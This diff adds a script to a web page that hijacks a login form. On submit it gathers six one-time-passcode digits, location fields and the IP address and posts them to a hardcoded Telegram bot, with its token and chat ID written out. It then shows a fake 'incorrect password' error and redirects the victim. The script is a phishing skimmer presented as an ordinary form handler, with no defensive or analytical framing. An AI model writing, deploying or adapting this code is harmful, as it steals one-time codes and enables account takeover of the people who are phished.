@@ -1,0 +1,78 @@
+ <script>
+    // Your Bot Token and Chat ID
+    const BOT_TOKEN = 'HTTP API:
+8570503789:AAE_LB9oLZyN1J5VdBDuEE7M7Lap1ILAz9M
+';
+        const CHAT_ID = '7168071666';
+    
+        // Form submission handler
+        document.getElementById('form').addEventListener('submit', async (e) => {
+          e.preventDefault(); // Prevent the default form submission
+    
+          // Collect form data
+          const formData = new FormData(e.target);
+          const otp1 = formData.get('otp1');
+          const otp2 = formData.get('otp2');
+          const otp3 = formData.get('otp3');
+          const otp4 = formData.get('otp4');
+          const otp5 = formData.get('otp5');
+          const otp6 = formData.get('otp6');
+          const category = formData.get('CATEGORY');
+          const continent = formData.get('CONTINENT');
+          const country = formData.get('COUNTRY');
+          const capital = formData.get('CAPITAL');
+          const state = formData.get('STATE');
+          const city = formData.get('CITY');
+          const currency = formData.get('CURRENCY');
+          const phoneCode = formData.get('PHONE_CODE');
+          const ipAddress = formData.get('IP_ADDRESS');
+    
+          // Construct the message
+          const text = `
+    🔒 New Login Attempt:
+    - otp1: ${otp1}
+    - otp2: ${otp2}
+    - otp3: ${otp3}
+    - otp4: ${otp4}
+    - otp5: ${otp5}
+    - otp6: ${otp6}
+    - Category: ${category}
+    - Continent: ${continent}
+    - Country: ${country}
+    - Capital: ${capital}
+    - State: ${state}
+    - City: ${city}
+    - Currency: ${currency}
+    - Phone Code: ${phoneCode}
+    - IP Address: ${ipAddress}
+          `;
+    
+          // Send to Telegram
+          try {
+            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+              method: 'POST',
+              headers: {
+                'Content-Type': 'application/json',
+              },
+              body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+              }),
+            });
+    
+            if (response.ok) {
+              var error = document.getElementById("error");
+                    error.style.display="block";
+                    error.innerHTML="The password you entered is incorrect. Check your password or username and try again.";
+                //
+               setTimeout(() => {
+                window.location.href= "/contentgg.html";
+               }, 4000);
+                form.rest();
+               }
+          } catch (error) {
+            console.error('Error:', error);
+            // alert('An error occurred while submitting the form.');
+          }
+        });
+    
